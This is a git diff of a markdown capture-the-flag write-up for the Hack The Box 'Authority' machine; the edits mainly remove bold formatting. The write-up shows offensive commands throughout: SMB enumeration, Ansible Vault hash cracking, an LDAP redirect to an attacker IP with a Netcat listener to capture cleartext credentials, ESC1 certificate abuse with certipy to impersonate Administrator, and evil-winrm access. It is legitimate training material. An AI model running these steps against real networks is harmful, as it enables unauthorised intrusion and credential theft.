@@ -30,9 +30,9 @@
 <h2 style="text-align:center;color:#595454"><span style="color:#ff7b00"></span> Nmap: SYN Initial Scan <span style="color:#ff7b00"></span></h2>
 <br></br>
 
-**We will begin this CTF with an Nmap scan, if you're following along with it I recommend making a folder structure like `/home/kali/htb/authority/nmap` to keep things a little clearer.**
+We will begin this CTF with an Nmap scan, if you're following along with it I recommend making a folder structure like `/home/kali/htb/authority/nmap` to keep things a little clearer.
 
-**By using Nmap, we can first scan for ports without additional information such as service or version. To do this, we use the `-sS` option (SYN scan) and save the output in our newly created `nmap` directory.**
+By using Nmap, we can first scan for ports without additional information such as service or version. To do this, we use the `-sS` option (SYN scan) and save the output in our newly created `nmap` directory.
 
 ```
 nmap -Pn -sS -T4 -p- -v 10.129.229.56 -oA authority_initial
@@ -53,7 +53,7 @@ nmap -Pn -sS -T4 -p- -v 10.129.229.56 -oA authority_initial
 <h3 style="text-align:center;color:#595454"><span style="color:#ff7b00"></span> Grep All Ports from Nmap Output <span style="color:#ff7b00"></span></h3>
 <br></br>
 
-**Use the `grep`, `cut`, and `paste` commands to extract only the open ports, separated by commas which we need for our next scan.**
+Use the `grep`, `cut`, and `paste` commands to extract only the open ports, separated by commas which we need for our next scan.
 
 ```
 grep -E '^[0-9]+/tcp[[:space:]]+open' authority_initial.nmap | cut -d '/' -f1 | paste -sd,
@@ -78,7 +78,7 @@ grep -E '^[0-9]+/tcp[[:space:]]+open' authority_initial.nmap | cut -d '/' -f1 | 
 
 <br></br>
 
-**For further enumeration, we use `-sV`, but instead of scanning all ports again, we reuse the list we just created. Ports marked as "unknown" are excluded, since they wouldn't provide reliable results.** 
+For further enumeration, we use `-sV`, but instead of scanning all ports again, we reuse the list we just created. Ports marked as "unknown" are excluded, since they wouldn't provide reliable results. 
 
 ```
 ┌──(kali㉿kali)-[~/htb/authority/nmap]
@@ -111,7 +111,7 @@ grep -E '^[0-9]+/tcp[[:space:]]+open' authority_initial.nmap | cut -d '/' -f1 | 
 
 <br></br>
 
-**Using `smbclient` we can try to get anonymous access to list all available shares.**
+Using `smbclient` we can try to get anonymous access to list all available shares.
 ```
 ┌──(kali㉿kali)-[~/htb/authority]
 └─$ smbclient -N -L //10.129.229.56/
@@ -124,7 +124,7 @@ grep -E '^[0-9]+/tcp[[:space:]]+open' authority_initial.nmap | cut -d '/' -f1 | 
 | **`-L`** | Get a list of shares available on a host |
 
 ![[Pasted image 20261114200741.png]]
-- **There are two non default SMB shares we can try to access as anonymous.**
+- There are two non default SMB shares we can try to access as anonymous.
 
 <br></br>
 
@@ -141,7 +141,7 @@ grep -E '^[0-9]+/tcp[[:space:]]+open' authority_initial.nmap | cut -d '/' -f1 | 
 
 <br></br>
 
-**The "Department Shares" directory has restricted access. Without the appropriate user credentials, we cannot access this share. Therefore, we can move on to the next one and potentially revisit it later once we have obtained valid credentials.**
+The "Department Shares" directory has restricted access. Without the appropriate user credentials, we cannot access this share. Therefore, we can move on to the next one and potentially revisit it later once we have obtained valid credentials.
 
 ```
 ┌──(kali㉿kali)-[~/htb/authority]
@@ -156,7 +156,7 @@ grep -E '^[0-9]+/tcp[[:space:]]+open' authority_initial.nmap | cut -d '/' -f1 | 
 
 <br></br>
 
-**By connecting to the `Development` share using `smbclient` without providing credentials, we can confirm that anonymous access is permitted.**
+By connecting to the `Development` share using `smbclient` without providing credentials, we can confirm that anonymous access is permitted.
 
 ```
 ┌──(kali㉿kali)-[~/htb/authority]
@@ -176,7 +176,7 @@ smb: \Automation\Ansible\> ls
   SHARE                               D        0  Fri Mar 17 09:20:48 2023
 ```
 
-**After browsing through the directory structure, we discover an `Automation/Ansible` directory containing several subdirectories, including `ADCS`, `LDAP`, `PWM` and `SHARE`.**
+After browsing through the directory structure, we discover an `Automation/Ansible` directory containing several subdirectories, including `ADCS`, `LDAP`, `PWM` and `SHARE`.
 
 <br></br>
 
@@ -192,7 +192,7 @@ smb: \Automation\Ansible\> ls
 
 <br></br>
 
-**To download files and directories recursively, we enable `recurse` and disable the interactive prompt using `prompt`. We can then use `mget` to download the entire `Ansible` directory and its contents.**
+To download files and directories recursively, we enable `recurse` and disable the interactive prompt using `prompt`. We can then use `mget` to download the entire `Ansible` directory and its contents.
 
 ```
 smb: \Automation\> recurse ON
@@ -215,7 +215,7 @@ smb: \Automation\> mget Ansible
 
 <br></br>
 
-**The following command recursively searches the specified folders for files containing sensitive keywords (passwords, secrets, API keys, tokens) and lists matching filenames.**
+The following command recursively searches the specified folders for files containing sensitive keywords (passwords, secrets, API keys, tokens) and lists matching filenames.
 
 ```
 ┌──(kali㉿kali)-[~/htb/authority/Ansible]
@@ -273,7 +273,7 @@ PWM/templates/tomcat-users.xml.j2
 cat PWM/defaults/main.yml
 ```
 
-**Searching through the files we just filtered, `main.yml` contains three vault hashes.** 
+Searching through the files we just filtered, `main.yml` contains three vault hashes. 
 
 ![[Pasted image 20261114213026.png|410]]
 
@@ -315,9 +315,9 @@ EOF
 
 ### Making the file Hashcat readable using John
 
-**At this stage, we use `ansible2john` to convert the Ansible Vault hash into a format that John the Ripper and Hashcat can process. Ansible Vault hashes use the `$ANSIBLE_VAULT;1.1;AES256` header, which identifies the encrypted data and its format.**
+At this stage, we use `ansible2john` to convert the Ansible Vault hash into a format that John the Ripper and Hashcat can process. Ansible Vault hashes use the `$ANSIBLE_VAULT;1.1;AES256` header, which identifies the encrypted data and its format.
 
-- **First confirm there is a module for Ansible in `2john` by simply using the `locate` command with wildcards at the beginning and the end to make sure we get every file:**
+- First confirm there is a module for Ansible in `2john` by simply using the `locate` command with wildcards at the beginning and the end to make sure we get every file:
 
 ```
 locate *2john*
@@ -325,13 +325,13 @@ locate *2john*
 
 ![[Pasted image 20261115190112.png]]
 
-**The command for `ansible2john` looks like this:**
+The command for `ansible2john` looks like this:
 ```
 ┌──(kali㉿kali)-[~/htb/authority/Ansible]
 └─$ ansible2john pwm_admin_login.txt > pwm_admin_login.hash
 ```
 
-**The `$ansible$` format is generated by `ansible2john` and can be used with password-cracking tools such as Hashcat or John the Ripper.**
+The `$ansible$` format is generated by `ansible2john` and can be used with password-cracking tools such as Hashcat or John the Ripper.
 ```
 ┌──(kali㉿kali)-[~/htb/authority/Ansible]
 └─$ cat pwm_admin_login.hash 
@@ -343,7 +343,7 @@ $ansible$0*0*2fe48d56e7e16f71c18abd22085f39f4fb11a2b9a456cf4b72ec825fc5b9809d*e0
 <h2 style="text-align:center;color:#595454"><span style="color:#ff7b00"></span> Cracking Ansible Vault Hash Password <span style="color:#ff7b00"></span></h2>
 <br></br>
 
-**Hashcat supports hundreds of hash types, each identified by a specific mode number. To find the correct one for our Ansible Vault hash, we search for "$ansible" on [Hashcat's Example Hashes](https://hashcat.net/wiki/doku.php?id=example_hashes) page, which lists example hashes alongside their corresponding mode. This confirms that mode `16900` is the correct choice for cracking Ansible Vault hashes.**
+Hashcat supports hundreds of hash types, each identified by a specific mode number. To find the correct one for our Ansible Vault hash, we search for "$ansible" on [Hashcat's Example Hashes](https://hashcat.net/wiki/doku.php?id=example_hashes) page, which lists example hashes alongside their corresponding mode. This confirms that mode `16900` is the correct choice for cracking Ansible Vault hashes.
 ### Hashcat
 ```
 ┌──(kali㉿kali)-[~/htb/authority/Ansible]
@@ -357,7 +357,7 @@ $ansible$0*0*2fe48d56e7e16f71c18abd22085f39f4fb11a2b9a456cf4b72ec825fc5b9809d*e0
 | **`pwm_admin_login.hash`**             | Hashcat readable vault hash file                             |
 | **`/usr/share/wordlists/rockyou.txt`** | Path to rockyou.txt wordlist containing millions of passwords                 |
 
-**We can repeat this with the two remaining hashes and will always get the same password: `!@#$%^&*`** 
+We can repeat this with the two remaining hashes and will always get the same password: `!@#$%^&*` 
 
 ```
 ┌──(kali㉿kali)-[~/htb/authority/Ansible]
@@ -372,7 +372,7 @@ $ansible$0*0*2fe48d56e7e16f71c18abd22085f39f4fb11a2b9a456cf4b72ec825fc5b9809d*e0
 
 <br></br>
 
-**The official documentation mentions how to decrypt the hash. To do this, we need the password we cracked using Hashcat. We repeat this step for all three `.txt` files.**
+The official documentation mentions how to decrypt the hash. To do this, we need the password we cracked using Hashcat. We repeat this step for all three `.txt` files.
 
 ```
 ┌──(kali㉿kali)-[~/htb/authority/Ansible] 
@@ -396,7 +396,7 @@ DevT3st@123
 
 ```
 
-**Now we need to find a service to enter these credentials. To find our next attack vector I will go back to `authority_detailed_scan.nmap` and list interesting services.** 
+Now we need to find a service to enter these credentials. To find our next attack vector I will go back to `authority_detailed_scan.nmap` and list interesting services. 
 
 > [!example]- Services
 > | Service                                   | Thoughts                                                                                                                          |
@@ -411,17 +411,17 @@ DevT3st@123
 
 <br></br>
 
-**Out of the services listed above, the web application stood out as the easiest next step.**
-**Navigating to [https://10.129.229.56:8443/](https://10.129.229.56:8443/) leads us to the Apache Tomcat application, where we access the "Configuration Editor". The password `pWm_@dm!N_!23` grants us access.**
+Out of the services listed above, the web application stood out as the easiest next step.
+Navigating to [https://10.129.229.56:8443/](https://10.129.229.56:8443/) leads us to the Apache Tomcat application, where we access the "Configuration Editor". The password `pWm_@dm!N_!23` grants us access.
 
 ![[Pasted image 20261116175026.png|394]]
 
-**Navigating the LDAP directory path `LDAP -> LDAP Directories -> default -> Connection`.** 
-**The page is used to configure the application's connection to the LDAP server. We are able to add a new value and delete the existing one. 
-We know that the LDAP service is running on port 389 this is important because LDAP is not encrypted. Add `ldap://<attacker_IP>:389` to the LDAP URLs.** 
+Navigating the LDAP directory path `LDAP -> LDAP Directories -> default -> Connection`. 
+The page is used to configure the application's connection to the LDAP server. We are able to add a new value and delete the existing one. 
+We know that the LDAP service is running on port 389 this is important because LDAP is not encrypted. Add `ldap://<attacker_IP>:389` to the LDAP URLs. 
 ![[Pasted image 20261116180626.png]]
 
-**Before we run `Test LDAP Profile`, start Netcat listener:** 
+Before we run `Test LDAP Profile`, start Netcat listener: 
 ```
 ┌──(kali㉿kali)-[~/htb/authority]
 └─$ nc -lvnp 389
@@ -436,19 +436,19 @@ We know that the LDAP service is running on port 389 this is important because L
 | **-n** | numeric-only IP addresses, no DNS |
 | **-p** | local port number                 |
 
-- **Then run `Test LDAP Profile`.**
+- Then run `Test LDAP Profile`.
 
 ![[Pasted image 20261115213928.png]]
-- **we successfully grabbed the ldap banner.**
-- **What we're looking at is the Distinguished Name (DN)** 
-- **`CN`: The Common Name is a new username we can make use of.**
+- we successfully grabbed the ldap banner.
+- What we're looking at is the Distinguished Name (DN) 
+- `CN`: The Common Name is a new username we can make use of.
 
-**The most interesting thing to mention here is that LDAP is once again unencrypted. Since we are listening on port 389 (LDAP), we can capture the credentials transmitted in cleartext between the web application and our machine.** 
+The most interesting thing to mention here is that LDAP is once again unencrypted. Since we are listening on port 389 (LDAP), we can capture the credentials transmitted in cleartext between the web application and our machine. 
 
-- **Found credentials: `svc_ldap`:`lDaP_1n_th3_cle4r!`**
+- Found credentials: `svc_ldap`:`lDaP_1n_th3_cle4r!`
 
 ![[Pasted image 20261118002429.png]]
-- **Wireshark displays an unencrypted LDAP Simple Bind Request in which the credentials for the svc_ldap service account are transmitted in plain text.**
+- Wireshark displays an unencrypted LDAP Simple Bind Request in which the credentials for the svc_ldap service account are transmitted in plain text.
 
 ---
 
@@ -456,7 +456,7 @@ We know that the LDAP service is running on port 389 this is important because L
 
 <br></br>
 
-**BloodHound is a powerful tool for Active Directory enumeration. To use it, we first collect data from the domain by generating a dump and then import it into BloodHound for visualization and analysis of potential attack paths.**
+BloodHound is a powerful tool for Active Directory enumeration. To use it, we first collect data from the domain by generating a dump and then import it into BloodHound for visualization and analysis of potential attack paths.
 
 ```
 nxc ldap 10.129.229.56 -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!' -d authority.htb --dns-server 10.129.229.56 --bloodhound -c All
@@ -476,21 +476,21 @@ nxc ldap 10.129.229.56 -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!' -d authority.htb --
 
 <br></br>
 
-**We can scan for known vulnerabilities with the following `certipy-ad` command.**
+We can scan for known vulnerabilities with the following `certipy-ad` command.
 
 ```
 certipy-ad find -u 'svc_ldap@authority.htb' -p 'lDaP_1n_th3_cle4r!' -dc-ip 10.129.229.56 -vulnerable
 ```
 
-**The output gives us a lot of useful information like the CA-Name, DNS Name (we can add this one to our host file using e.g. `sudo nano /etc/hosts`) and the Template Name.** 
-**This will be important for commands we will use in the following steps.**
+The output gives us a lot of useful information like the CA-Name, DNS Name (we can add this one to our host file using e.g. `sudo nano /etc/hosts`) and the Template Name. 
+This will be important for commands we will use in the following steps.
 
 ![[Pasted image 20261115222108.png]]
 
 ![[Pasted image 20261115223949.png]]
 
 ![[Pasted image 20261116213744.png]]
-**Only Domain Computers can use the CorpVPN template.**
+Only Domain Computers can use the CorpVPN template.
 
 <br></br>
 
@@ -503,12 +503,12 @@ certipy-ad find -u 'svc_ldap@authority.htb' -p 'lDaP_1n_th3_cle4r!' -dc-ip 10.12
 <h2 style="text-align:center;color:#595454"><span style="color:#ff7b00"></span> Checking  ms-DS-MachineAccountQuota <span style="color:#ff7b00"></span></h2>
 <br></br>
 
-**It's possible to give domain users the permission to create domain computers, we can check if the user `svc_ldap` is permitted to do so. The `netexec` command below will output how many we can add to the domain.**
+It's possible to give domain users the permission to create domain computers, we can check if the user `svc_ldap` is permitted to do so. The `netexec` command below will output how many we can add to the domain.
 
 ```
 netexec ldap 10.129.229.56 -u svc_ldap -p 'lDaP_1n_th3_cle4r!' -M maq
 ```
-- **`-M maq`: is the Module for `MachineAccountQuota`**
+- `-M maq`: is the Module for `MachineAccountQuota`
 
 ![[pasted-image-computerquata10.png]]
 
@@ -523,7 +523,7 @@ netexec ldap 10.129.229.56 -u svc_ldap -p 'lDaP_1n_th3_cle4r!' -M maq
 
 <h3 style="text-align:center;color:#595454"><span style="color:#ff7b00"></span> Add a Machine Account <span style="color:#ff7b00"></span></h3>
 
-**While `svc_ldap` has enrollment rights on the `ClientAuth` template as a member of `Domain Users`, the vulnerable `CorpVPN` template is only enrollable by Domain Computer accounts — which is why we first need to create one using the Machine Account Quota.**
+While `svc_ldap` has enrollment rights on the `ClientAuth` template as a member of `Domain Users`, the vulnerable `CorpVPN` template is only enrollable by Domain Computer accounts — which is why we first need to create one using the Machine Account Quota.
 <br></br>
 
 ```
@@ -533,9 +533,9 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 [*] Successfully added machine account PENTEST$ with password S3cUrP455w0rD!.
 ```
-- **The new Domain Computer was created successfully**
+- The new Domain Computer was created successfully
 
-**The earlier `certipy-ad find -vulnerable` output flagged `CorpVPN` as vulnerable to ESC1: it allows enrollee-supplied subject names, grants Client Authentication, and `Domain Computers` have enrollment rights on it. This makes it the right template to target for impersonating the Administrator.** 
+The earlier `certipy-ad find -vulnerable` output flagged `CorpVPN` as vulnerable to ESC1: it allows enrollee-supplied subject names, grants Client Authentication, and `Domain Computers` have enrollment rights on it. This makes it the right template to target for impersonating the Administrator. 
 ```
 certipy-ad req -username 'PENTEST$' -password 'S3cUrP455w0rD!' -ca AUTHORITY-CA -dc-ip 10.129.229.56 -template CorpVPN -upn administrator@authority.htb -dns authority.htb
 
@@ -553,13 +553,13 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote certificate and private key to 'administrator_authority.pfx'
 ```
 
-**We can use this certificate to authenticate as administrator to change the users password, to do so we can use `-ldap-shell` which starts an interactive shell.**
+We can use this certificate to authenticate as administrator to change the users password, to do so we can use `-ldap-shell` which starts an interactive shell.
 ```
 certipy-ad auth -ldap-shell -pfx administrator_authority.pfx -dc-ip 10.129.229.56 -username administrator -domain authority.htb
 ```
 
-**The `help` command lists commands, their syntax and a short description.** 
-**The syntax to change the password would be:**
+The `help` command lists commands, their syntax and a short description. 
+The syntax to change the password would be:
 
 ```
 change_password administrator N3wP455w0rD
@@ -567,7 +567,7 @@ change_password administrator N3wP455w0rD
 
 ![[Pasted image 20261116223447.png]]
 
-**The password was changed successfully, now we can login to the domain as administrator.**
+The password was changed successfully, now we can login to the domain as administrator.
 
 <br></br>
 
@@ -577,11 +577,13 @@ change_password administrator N3wP455w0rD
 
 <br></br>
 
-**Looking into the Nmap scan once more port `5985` is open by default the service running here is `WinRM HTTP`. Making use of `evil-winrm` connecting remotely to the domain as administrator.** 
+Looking into the Nmap scan once more port `5985` is open by default the service running here is `WinRM HTTP`. Making use of `evil-winrm` connecting remotely to the domain as administrator. 
 ```
 evil-winrm -i 10.129.229.56 -u administrator -p 'N3wP455w0rD'
 ```
 
 ![[Pasted image 20261116223739.png]]
+
+---
 
 ***And that's it. In a real-world engagement, we would move laterally, gather information about the customer, and possibly deploy a backdoor. In a CTF, however, all we're after are the user and root flags. I won't explain how to find them, since they aren't hard to find, and I don't want to give the impression that we do all of this just for a flag. The knowledge we gain from this kind of gamified learning matters far more than any ranking or level we might reach.***
